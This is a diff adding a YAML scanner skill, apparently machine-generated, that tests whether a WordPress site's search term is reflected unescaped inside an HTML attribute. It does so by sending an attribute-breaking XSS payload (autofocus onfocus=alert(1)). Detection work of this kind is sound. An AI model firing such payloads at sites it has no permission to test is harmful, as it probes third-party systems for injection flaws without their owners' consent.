@@ -1,0 +1,42 @@
+# A skill that runs: wp-reflect-search-attr-break, produced by the skill compiler.
+#
+# Honesty note: the payload proves only unescaped reflection; exploitation depends on the theme context the probe does not verify.
+name: wp-reflect-search-attr-break
+version: 1
+domain: web
+description: Does the search term land inside an HTML attribute unescaped, letting a double quote break
+  out? Tests an attribute-breaking variant of ?s=.
+inputs:
+- name: target
+  kind: url
+  required: true
+  help: the site root, for example https://host
+- name: path
+  kind: path
+  required: false
+  default: ''
+  help: the endpoint to probe, for example /go
+steps:
+- id: baseline
+  tool: http
+  args:
+    url: '{target}{path}'
+- id: variant
+  tool: http
+  args:
+    url: '{target}{path}/?s=x" autofocus onfocus=alert(1) '
+proof:
+  kind: records
+  record_kind: http
+  min: 2
+allowed_tools:
+- http
+rule:
+  kind: body_reflect
+  baseline: baseline
+  variant: variant
+  marker: autofocus onfocus=alert(1)
+  check_id: web-wp-reflect-search-attr-break
+  severity: high
+notes: 'Honesty note: the payload proves only unescaped reflection; exploitation depends on the theme
+  context the probe does not verify.'
